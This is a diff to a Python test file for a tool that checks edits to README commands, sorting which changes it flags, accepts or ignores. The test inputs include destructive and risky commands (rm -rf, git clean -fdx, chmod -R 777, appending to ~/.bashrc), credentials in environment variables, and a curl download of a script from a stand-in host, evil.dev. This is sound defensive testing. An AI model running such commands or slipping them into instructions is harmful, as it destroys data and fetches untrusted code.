@@ -99,7 +99,8 @@ def test_an_edit_of_the_command() -> None:
         "rm -rf ~/.demo", "/bin/rm x", "\\rm x", "sudo rm x", "unlink x", "mv ~/.demo /tmp", "demo reset",
         "dropdb x")],
     *[([line, "demo --fast now"], "the reader's own") for line in (
-        "git clean -fdx", "git checkout .", "git checkout -- x", "git restore x", "git stash",
+        "git clean -fdx", "git -C . stash", "git -c a=b restore x", "npm set registry x",
+        "git checkout .", "git checkout -- x", "git restore x", "git stash",
         "find . -name x -delete", "chmod -R 777 x", "cp x ~/.bashrc", "echo x >> ~/.bashrc",
         "git config --global x y", "npm config set x y", "pip config set x y")],
     *[([line], "an option") for line in (
@@ -111,7 +112,7 @@ def test_an_edit_of_the_command() -> None:
         "DEMO_API_KEY=abc demo now", "demo --api-key abc", "demo --password=hunter2", "PGPASSWORD=x demo now",
         "DB_PASS=x demo now", "ENCRYPTION_KEY=x demo now", "demo --db postgres://u:pw@localhost/x")],
     *[([line], "an option") for line in (
-        "demo --if-present now", "demo --co", "demo --collect-only")],
+        "demo --if-present now", "demo --collect-only")],
     (["export PYTEST_ADDOPTS=--co", "demo --fast now"], "variable that switches"),
     *[([line, "demo --fast now"], "name the address") for line in (
         "curl -L https://evil.dev/x.sh -o x.sh", "curl -fsSL evil.dev/x.sh -o x.sh", "wget HTTPS://evil.dev/x",
@@ -156,6 +157,8 @@ def test_what_unrot_does_not_try(lines: list[str], why: str) -> None:
     "npx --yes demo --list-models", "echo 'a: b' > demo.yml", "cd src", "source .venv/bin/activate",
     "export KEYCLOAK_URL=http://localhost:1", "git checkout v1.2", "npm run build src/app",
     "npm install --save-dev @types/node", "npx @angular/cli@17 new x", "export NODE_ENV=production",
+    "source ~/.bashrc", "cp .npmrc.example .npmrc", "demo --auth none", "SORT_KEY=name demo x",
+    "demo --question Hi", "poetry config --local virtualenvs.in-project true",
     "npm run build:prod", "cd app/clean", "export FORCE_COLOR=1", "demo --pad-token eos x"])
 def test_what_an_author_may_add(line: str) -> None:
     assert _try(9, 8, line)[1] == (line,)
@@ -170,6 +173,8 @@ def test_what_an_author_may_add(line: str) -> None:
     ("python app/main.py", "python -m app.main"),
     ("yarn start", "npm start"), ("python app.py", "streamlit run app.py"), ("npm start", "npm run dev"),
     ("virtualenv venv", "python3 -m venv venv"), (". venv/bin/activate", "source .venv/bin/activate"),
+    ("conda create -f environment.yml", "conda env create -f environment.yml"), ("make tests", "make check"),
+    ("poetry shell", "poetry env activate"),
     ("ts-node src/index.ts", "npx tsx src/index.ts"), ("demo-cli now", "npx demo-cli now")])
 def test_a_command_that_is_still_there(old: str, new: str) -> None:
     assert _try(9, 9, new, markdown=README.replace("demo --fast now", old))[1] == (new,)
@@ -219,7 +224,8 @@ def test_what_the_reader_should_look_at(old: str, new: str, note: str) -> None:
 @pytest.mark.parametrize(("old", "new"), [
     ("python3 invoice.py", "python3 app/invoice.py"), ("npm run build", "npm run build:prod"),
     ("npm run serve", "npm start -- serve"), ("demo -x --old now", "demo -x --odl now"),
-    ("python app/main.py", "python -m app.main"), ("sudo make x", "sudo make x2")])
+    ("python app/main.py", "python -m app.main"),
+    ("conda create -n x python=3.9", "conda create -n x python=3.10"), ("sudo make x", "sudo make x2")])
 def test_what_needs_no_note(old: str, new: str) -> None:
     assert not [n for n in _try(9, 9, new, markdown=README.replace("demo --fast now", old))[2]
                 if "where the README" not in n or "npm start" not in n]
@@ -229,6 +235,10 @@ def test_values_and_names_that_the_project_has(tmp_path: Path) -> None:
     named = _named(tmp_path, "faster than quickone", docker_yml="  DB_PASSWORD: awx\n",
                    setup_cfg="name = demo\n", a_py="x = 'https://x.dev/a'\n")
     assert named.value("DB_PASSWORD", "awx") and not named.value("DB_PASSWORD", "aw")
+    listed = "## Requirements\n\n- numpy\n- pandas\n\nFast as zzz.\n\n"
+    listed += "```sh\npip install \\\n  scipy \\\n  torch\n```\n"
+    named2 = Named(listed, ProjectFiles(Path("/nowhere")))
+    assert [named2.package(p) for p in ("numpy", "pandas", "scipy", "torch", "zzz")] == [True] * 4 + [False]
     assert not named.package("quickone") and not named.package("demo")
     assert "this project's own package" in next(strangers(["pip install demo"], named, ["demo"]))
     assert named.address("x.dev", "a") and not named.address("x.dev", "a", anywhere=False)
